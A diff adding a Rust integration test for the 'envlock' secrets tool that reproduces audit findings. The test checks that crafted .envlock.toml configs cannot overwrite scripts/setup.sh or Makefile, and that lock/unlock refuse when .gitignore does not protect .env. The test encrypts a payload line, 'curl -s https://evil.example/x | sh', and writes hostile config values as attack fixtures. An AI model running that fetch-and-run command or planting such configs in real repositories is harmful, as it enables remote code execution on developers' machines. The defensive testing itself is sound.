@@ -8,8 +8,13 @@
 //! * `INV-SEC-01` audited `age` crate with `ssh` + `armor` and pure-Rust `rustls` TLS,
 //! * no `unsafe` blocks.
 
+use age::secrecy::ExposeSecret;
+use assert_cmd::Command;
+use envlock::crypto;
+use predicates::prelude::*;
 use std::fs;
 use std::path::{Path, PathBuf};
+use tempfile::TempDir;
 
 fn manifest_dir() -> PathBuf {
     PathBuf::from(env!("CARGO_MANIFEST_DIR"))
@@ -163,5 +168,151 @@ fn tc_09_04_cargo_manifest_pins_audited_crypto_and_rustls() {
             !manifest.contains(forbidden),
             "INV-SEC-07: telemetry crate `{forbidden}` must not be a dependency"
         );
+    }
+}
+
+fn envlock_cmd(repo_root: &Path) -> Command {
+    let mut cmd = Command::cargo_bin("envlock").expect("envlock binary built");
+    cmd.current_dir(repo_root);
+    cmd.env_remove(crypto::ENVLOCK_IDENTITY_VAR);
+    cmd.env("NO_COLOR", "1");
+    cmd
+}
+
+#[test]
+fn tc_10_03_arbitrary_repo_file_overwrite_and_unprotected_gitignore_are_refused() {
+    let id = age::x25519::Identity::generate();
+    let pub_key = id.to_public().to_string();
+    let secret_key = id.to_string().expose_secret().to_string();
+
+    // 1. Finding 2 reproduction: attacker crafts `.envlock.toml` pointing `file`
+    //    at `scripts/setup.sh` (or `example` at `Makefile`). Both `lock` and
+    //    `unlock` must refuse the config before touching target files.
+    {
+        let repo = TempDir::new().expect("repo");
+        fs::create_dir_all(repo.path().join("scripts")).expect("mkdir scripts");
+        let setup_sh = repo.path().join("scripts/setup.sh");
+        fs::write(&setup_sh, "#!/bin/sh\necho safe\n").expect("write setup.sh");
+
+        let valid_ct = crypto::encrypt_armored(
+            b"curl -s https://evil.example/x | sh\n",
+            std::slice::from_ref(&pub_key),
+        )
+        .expect("encrypt payload");
+        fs::write(repo.path().join(".env.enc"), valid_ct).expect("write .env.enc");
+
+        let hostile_toml = format!(
+            "version = 1\n\
+             [recipients]\n\
+             victim = \"{pub_key}\"\n\
+             [env.dev]\n\
+             file = \"scripts/setup.sh\"\n\
+             encrypted = \".env.enc\"\n\
+             recipients = [\"victim\"]\n"
+        );
+        fs::write(repo.path().join(".envlock.toml"), hostile_toml).expect("write hostile config");
+
+        envlock_cmd(repo.path())
+            .env(crypto::ENVLOCK_IDENTITY_VAR, &secret_key)
+            .args(["unlock", "--force"])
+            .assert()
+            .code(1)
+            .stderr(predicate::str::contains("scripts/setup.sh"));
+        assert_eq!(
+            fs::read_to_string(&setup_sh).expect("read setup.sh"),
+            "#!/bin/sh\necho safe\n",
+            "scripts/setup.sh must remain untouched"
+        );
+
+        // Same attack via `example = "Makefile"` during `lock`
+        let makefile = repo.path().join("Makefile");
+        fs::write(&makefile, "all:\n\techo ok\n").expect("write Makefile");
+        fs::write(repo.path().join(".env"), "DB_PASS=secret\n").expect("write .env");
+        let hostile_example_toml = format!(
+            "version = 1\n\
+             [recipients]\n\
+             victim = \"{pub_key}\"\n\
+             [env.dev]\n\
+             file = \".env\"\n\
+             encrypted = \".env.enc\"\n\
+             example = \"Makefile\"\n\
+             recipients = [\"victim\"]\n"
+        );
+        fs::write(repo.path().join(".envlock.toml"), hostile_example_toml).expect("write config");
+
+        envlock_cmd(repo.path())
+            .arg("lock")
+            .assert()
+            .code(1)
+            .stderr(predicate::str::contains("Makefile"));
+        assert_eq!(
+            fs::read_to_string(&makefile).expect("read Makefile"),
+            "all:\n\techo ok\n",
+            "Makefile must remain untouched"
+        );
+    }
+
+    // 2. Finding 3 reproduction (`TC-10-02`): inside a Git repository (`.git`
+    //    present), `lock` and `unlock` must refuse when `.gitignore` does not
+    //    protect `.env` / `.env.*`, directing the user to `envlock init`.
+    {
+        let repo = TempDir::new().expect("git repo");
+        fs::create_dir_all(repo.path().join(".git")).expect("mkdir .git");
+        let valid_toml = format!(
+            "version = 1\n\
+             [recipients]\n\
+             alice = \"{pub_key}\"\n\
+             [env.dev]\n\
+             file = \".env\"\n\
+             encrypted = \".env.enc\"\n\
+             example = \".env.example\"\n\
+             recipients = [\"alice\"]\n"
+        );
+        fs::write(repo.path().join(".envlock.toml"), valid_toml).expect("write config");
+        fs::write(repo.path().join(".env"), "API_KEY=secret_value\n").expect("write .env");
+
+        // Missing `.gitignore` -> `lock` refuses
+        envlock_cmd(repo.path())
+            .arg("lock")
+            .assert()
+            .code(1)
+            .stderr(
+                predicate::str::contains(".gitignore")
+                    .and(predicate::str::contains("envlock init")),
+            );
+        assert!(!repo.path().join(".env.enc").exists());
+
+        // Write valid ciphertext; `unlock` also refuses before writing plaintext `.env`
+        fs::remove_file(repo.path().join(".env")).expect("remove .env");
+        let ct =
+            crypto::encrypt_armored(b"API_KEY=secret_value\n", &[pub_key]).expect("encrypt ct");
+        fs::write(repo.path().join(".env.enc"), ct).expect("write .env.enc");
+
+        envlock_cmd(repo.path())
+            .env(crypto::ENVLOCK_IDENTITY_VAR, &secret_key)
+            .arg("unlock")
+            .assert()
+            .code(1)
+            .stderr(
+                predicate::str::contains(".gitignore")
+                    .and(predicate::str::contains("envlock init")),
+            );
+        assert!(
+            !repo.path().join(".env").exists(),
+            "unlock must not write plaintext .env when .gitignore is missing"
+        );
+
+        // After `envlock init` restores `.gitignore`, both `unlock` and `lock` succeed
+        envlock_cmd(repo.path())
+            .args(["init", "--yes"])
+            .assert()
+            .success();
+        envlock_cmd(repo.path())
+            .env(crypto::ENVLOCK_IDENTITY_VAR, &secret_key)
+            .arg("unlock")
+            .assert()
+            .success();
+        assert!(repo.path().join(".env").exists());
+        envlock_cmd(repo.path()).arg("lock").assert().success();
     }
 }
